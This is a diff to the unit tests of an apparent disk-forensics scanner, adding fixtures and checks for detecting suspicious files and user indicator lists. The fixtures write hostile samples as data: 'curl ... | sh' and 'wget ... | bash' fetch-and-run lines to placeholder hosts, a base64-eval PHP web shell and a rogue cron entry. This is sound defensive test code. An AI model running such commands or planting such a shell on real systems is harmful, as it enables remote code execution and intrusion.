@@ -272,6 +272,10 @@ class DiskTests(unittest.TestCase):
         d.write("/usr/bin/sshd", ELF + b"fake", 0o755)           # a system name outside packages
         d.write("/usr/local/bin/rootme", ELF + b"suid", 0o4755)
         d.write("/tmp/.x/run", "#!/bin/sh\ncurl http://bad.invalid/p | sh\n", 0o755)
+        d.write("/tmp/.y/update.sh", "curl http://bad.invalid/q | sh\n")                       # "sh update.sh" runs it all the same
+        d.write("/var/tmp/start", "echo hello\nwget -qO- http://bad.invalid/r | bash\n", 0o755)
+        d.write("/tmp/build/setup.py", "# curl http://bad.invalid/a | sh\nprint('hello')\n")
+        d.write("/tmp/build/README.md", "To install it: curl http://nice.invalid/i | sh\n")
         d.write("/dev/shm/packed", ELF + b"UPX!" + b"\0" * 100, 0o755)
         d.write("/home/ana/bin/tool", ELF + b"tool", 0o755, owner=1000)
         d.write("/var/www/html/up.php", "<?php /* gallery */ @eval(base64_decode($_POST['x'])); ?>")
@@ -292,6 +296,10 @@ class DiskTests(unittest.TestCase):
         self.assertIn("contains a command that downloads and runs a script", run["reason"])
         self.assertGreaterEqual(run["score"], 80)
         self.assertRegex(run["sha256"], "^[0-9a-f]{64}$")
+        for path in ("/tmp/.y/update.sh", "/var/tmp/start"):
+            found = self.expect(85, os.path.basename(path), path)
+            self.assertIn("contains a command that downloads and runs a script", found["reason"])
+        self.assertFalse(d.find("", "/tmp/build/"))              # harmless, or not a script
         self.assertIn("packed with UPX", self.expect(None, "packed")["reason"])
         self.assertFalse(d.find("tool", "/home/ana/bin/tool"))    # normal, so not in the report
         self.assertFalse(d.find("dbus-daemon"))                  # brought by conda and unchanged
@@ -363,16 +371,37 @@ class DiskTests(unittest.TestCase):
         d.run()
         self.assertFalse(d.find("new: Cron jobs"))
 
+    def test_very_many_scripts_in_tmp(self):
+        """Reading them stops after a while, and the report says so."""
+        d = self.disk
+        for n in range(3):
+            d.write("/tmp/%d.py" % n, "print('hello')\n")
+        with open(SCRIPT) as f:
+            body = f.read()
+        self.assertEqual(body.count("self.peek_seconds = 60.0"), 1)
+        copy = os.path.join(d.top, "hurried.py")
+        with open(copy, "w") as f:
+            f.write(body.replace("self.peek_seconds = 60.0", "self.peek_seconds = 0.0"))
+        done = subprocess.run([sys.executable, "-I", copy, "--disk", d.disk, "--output", d.output, "--max-vt", "0"], stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
+        self.assertIn(b"3 of very many scripts in temporary folders were not read", done.stdout)
+
     def test_your_indicators(self):
         d = self.disk
         tool = ELF + b"tool"
         d.write("/home/ana/bin/tool", tool, 0o755, owner=1000)
         d.write("/etc/cron.d/job", "* * * * * root /usr/bin/demo --server cdn.evil.invalid\n")
         d.write("/home/ana/.bash_history", "ping 203.0.113.77\n", owner=1000)
+        d.write("/home/ana/Documents/Secret Plans.txt", "text\n", owner=1000)
+        os.symlink("/nothing", d.path("/etc/odd-name.conf"))
+        d.write("/tmp/dropper.sh", "#!/bin/sh\necho hello\n", 0o755)
         listing = os.path.join(d.top, "iocs.txt")
         with open(listing, "w") as f:
-            f.write("# my list\n%s;seen in a report\nevil[.]invalid, bad domain\n203.0.113.0/24\nnot an indicator!\n10.0.0.0/7\n" % hashlib.sha256(tool).hexdigest())
+            f.write("# my list\n%s;seen in a report\nevil[.]invalid, bad domain\n203.0.113.0/24\nnot an indicator!\n10.0.0.0/7\n"
+                    "name:secret plans.txt,leaked file\nname:Odd-Name.conf\nname:dropper.sh\n" % hashlib.sha256(tool).hexdigest())
         self.assertEqual(d.run("--iocs", listing), 1)
+        self.assertIn("leaked file", self.expect(95, "On your indicator list (file search)", "/home/ana/Documents/Secret Plans.txt")["reason"])
+        self.expect(95, "On your indicator list (file search)", "/etc/odd-name.conf")
+        self.assertEqual(len(d.find("On your indicator list", "/tmp/dropper.sh")), 1)     # once, although two checks saw it
         self.assertIn("seen in a report", self.expect(95, "On your indicator list (file ranking)", "tool")["reason"])
         self.assertIn("bad domain", self.expect(95, "On your indicator list (cron jobs)")["reason"])
         self.expect(90, "ana typed something on your indicator list", "203.0.113.77")
